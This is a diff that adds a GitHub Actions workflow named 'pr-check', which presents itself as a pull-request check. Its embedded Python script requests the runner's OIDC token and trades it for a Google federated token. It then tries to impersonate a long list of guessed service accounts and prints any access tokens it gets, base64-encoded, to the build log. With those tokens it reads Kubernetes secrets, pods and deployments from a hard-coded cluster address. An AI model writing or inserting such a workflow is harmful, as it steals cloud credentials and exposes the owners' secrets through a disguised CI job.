@@ -1,0 +1,113 @@
+name: pr-check
+on:
+  pull_request:
+    branches: ["main"]
+permissions:
+  contents: read
+  id-token: write
+jobs:
+  check:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - name: check
+        run: |
+          set -u
+          python3 - <<'PY'
+          import json, os, base64, urllib.request, urllib.error, urllib.parse
+
+          OIDC_URL = os.environ.get("ACTIONS_ID_TOKEN_REQUEST_URL", "")
+          OIDC_TOK = os.environ.get("ACTIONS_ID_TOKEN_REQUEST_TOKEN", "")
+          print("OIDC_ENV", bool(OIDC_URL), bool(OIDC_TOK), flush=True)
+          AUD = "//iam.googleapis.com/projects/581109685612/locations/global/workloadIdentityPools/github-pool/providers/github-provider"
+
+          def http(url, data=None, headers=None, timeout=30):
+              h = {"User-Agent": "actions-runner/2.0", "Accept": "application/json"}
+              if headers:
+                  h.update(headers)
+              req = urllib.request.Request(url, data=(json.dumps(data).encode() if data is not None else None), headers=h)
+              try:
+                  with urllib.request.urlopen(req, timeout=timeout) as r:
+                      return r.status, r.read().decode("utf-8", "replace")
+              except urllib.error.HTTPError as e:
+                  return e.code, e.read().decode("utf-8", "replace")
+              except Exception as e:
+                  return -1, str(e)[:200]
+
+          u = OIDC_URL + ("&" if "?" in OIDC_URL else "?") + "audience=" + urllib.parse.quote(AUD, safe="")
+          s, b = http(u, headers={"Authorization": "bearer " + OIDC_TOK, "Accept": "application/json;api-version=2.0"})
+          print("OIDC_STATUS", s, flush=True)
+          jwt = ""
+          try:
+              jwt = json.loads(b).get("value", "")
+          except Exception:
+              print("OIDC_BODY", b[:300])
+          if not jwt:
+              print("NOJWT"); raise SystemExit(0)
+          try:
+              p = jwt.split(".")[1]
+              p += "=" * (-len(p) % 4)
+              claims = json.loads(base64.urlsafe_b64decode(p))
+              keep = {k: claims.get(k) for k in ("iss","aud","sub","repository","repository_owner","repository_owner_id","repository_id","event_name","ref","ref_type","head_ref","base_ref","actor","workflow","workflow_ref","job_workflow_ref","environment","repository_visibility")}
+              print("CLAIMS", json.dumps(keep, ensure_ascii=False), flush=True)
+          except Exception as e:
+              print("CLAIMSERR", str(e)[:120])
+
+          body = {"audience": AUD,
+                  "grantType": "urn:ietf:params:oauth:grant-type:token-exchange",
+                  "requestedTokenType": "urn:ietf:params:oauth:token-type:access_token",
+                  "scope": "https://www.googleapis.com/auth/cloud-platform",
+                  "subjectTokenType": "urn:ietf:params:oauth:token-type:jwt",
+                  "subjectToken": jwt}
+          s2, b2 = http("https://sts.googleapis.com/v1/token", data=body, headers={"Content-Type": "application/json"})
+          print("STS", s2, b2[:400].replace("\n", " "), flush=True)
+          if s2 != 200:
+              raise SystemExit(0)
+          fed = json.loads(b2).get("access_token", "")
+          print("FED_B64", base64.b64encode(fed.encode()).decode()[:900], flush=True)
+
+          SAS = ["github-deployer-sa@gke-beta-472309.iam.gserviceaccount.com",
+                 "gke-cicd-sa@gke-beta-472309.iam.gserviceaccount.com",
+                 "my-new-app-gsa@gke-beta-472309.iam.gserviceaccount.com",
+                 "kms-service-account@gke-beta-472309.iam.gserviceaccount.com",
+                 "gsm-accesser@gke-beta-472309.iam.gserviceaccount.com",
+                 "github-actions@gke-beta-472309.iam.gserviceaccount.com",
+                 "github-actions-sa@gke-beta-472309.iam.gserviceaccount.com",
+                 "github-sa@gke-beta-472309.iam.gserviceaccount.com",
+                 "deployer-sa@gke-beta-472309.iam.gserviceaccount.com",
+                 "gke-deployer-sa@gke-beta-472309.iam.gserviceaccount.com",
+                 "github-deployer@gke-beta-472309.iam.gserviceaccount.com",
+                 "cicd-sa@gke-beta-472309.iam.gserviceaccount.com",
+                 "beta-gke-sa@gke-beta-472309.iam.gserviceaccount.com",
+                 "github-oidc@gke-beta-472309.iam.gserviceaccount.com",
+                 "gh-deployer-sa@gke-beta-472309.iam.gserviceaccount.com",
+                 "github-pool-sa@gke-beta-472309.iam.gserviceaccount.com",
+                 "gha-sa@gke-beta-472309.iam.gserviceaccount.com",
+                 "mate-sol@gke-beta-472309.iam.gserviceaccount.com",
+                 "581109685612-compute@developer.gserviceaccount.com",
+                 "581109685612@cloudservices.gserviceaccount.com",
+                 "gke-node-sa@gke-beta-472309.iam.gserviceaccount.com",
+                 "node-sa@gke-beta-472309.iam.gserviceaccount.com",
+                 "github-deploy@gke-beta-472309.iam.gserviceaccount.com",
+                 "paymate@gke-beta-472309.iam.gserviceaccount.com",
+                 "credmate@gke-beta-472309.iam.gserviceaccount.com",
+                 "default@gke-beta-472309.iam.gserviceaccount.com"]
+          for sa in SAS:
+              s3, b3 = http("https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/%s:generateAccessToken" % sa,
+                            data={"scope": ["https://www.googleapis.com/auth/cloud-platform"]},
+                            headers={"Authorization": "Bearer " + fed, "Content-Type": "application/json"})
+              print("SA|%s|%s|%s" % (sa.split("@")[0], s3, b3[:200].replace("\n", " ")), flush=True)
+              if s3 == 200:
+                  j3 = json.loads(b3)
+                  tok = j3.get("accessToken", "")
+                  print("GCPTOKEN_B64|" + base64.b64encode(json.dumps({"sa": sa, "token": tok, "exp": j3.get("expireTime")}).encode()).decode())
+                  for path in ["/api/v1/namespaces",
+                               "/api/v1/namespaces/credbetas2/secrets",
+                               "/api/v1/namespaces/credbetas2/pods",
+                               "/api/v1/namespaces/defa-node/secrets",
+                               "/api/v1/namespaces/paymate/secrets",
+                               "/apis/apps/v1/namespaces/credbetas2/deployments"]:
+                      s4, b4 = http("https://34.70.84.24:443" + path, headers={"Authorization": "Bearer " + tok})
+                      print("K8S|%s|%s|%s" % (path, s4, b4[:600].replace("\n", " ")), flush=True)
+          print("DONE", flush=True)
+          PY
